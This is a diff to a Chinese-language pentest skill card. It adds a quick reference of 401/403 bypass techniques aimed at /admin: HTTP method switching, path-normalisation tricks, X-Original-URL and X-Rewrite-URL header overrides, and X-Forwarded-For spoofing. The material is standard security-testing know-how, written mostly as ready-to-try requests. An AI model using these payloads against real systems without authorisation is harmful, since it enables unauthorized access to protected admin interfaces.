@@ -141,6 +141,50 @@ curl -sk -x "http://<PROXY_HOST>:<PROXY_PORT>" -H "User-Agent: $UA" -o /dev/null
 curl -s -x "socks5h://127.0.0.1:<PORT>" -o /dev/null -w 'egress %{http_code}\n' https://api.ipify.org
 ```
 
+### 补充：401-403-bypass-techniques 的可执行细节
+
+> 源卡 `hermes-skills/security/401-403-bypass-techniques/SKILL.md`（12502 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**2. HTTP METHOD BYPASS**
+
+```bash
+GET  /admin → 403
+POST /admin → 200  ✓
+PUT  /admin → 200  ✓
+PATCH /admin → 200  ✓
+DELETE /admin → 200  ✓
+OPTIONS /admin → 200  ✓ (may leak allowed methods)
+TRACE /admin → 200  ✓ (may reflect headers — XST)
+HEAD /admin → 200  ✓ (same as GET but no body — confirms access)
+```
+
+**9. QUICK REFERENCE — KEY PAYLOADS**
+
+```http
+# Top 10 quick-wins (try these first)
+GET /admin/     HTTP/1.1        # trailing slash
+GET /Admin      HTTP/1.1        # case change
+GET /admin%20   HTTP/1.1        # trailing space
+GET /./admin    HTTP/1.1        # dot segment
+GET //admin     HTTP/1.1        # double slash
+POST /admin     HTTP/1.1        # method change
+GET / HTTP/1.1                  # X-Original-URL bypass
+X-Original-URL: /admin
+GET /admin HTTP/1.1             # IP whitelist bypass
+X-Forwarded-For: 127.0.0.1
+GET /admin;.css HTTP/1.1        # IIS path param
+```
+
+**3. HEADER-BASED BYPASS**
+
+```http
+GET / HTTP/1.1
+X-Original-URL: /admin
+
+GET / HTTP/1.1
+X-Rewrite-URL: /admin
+```
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
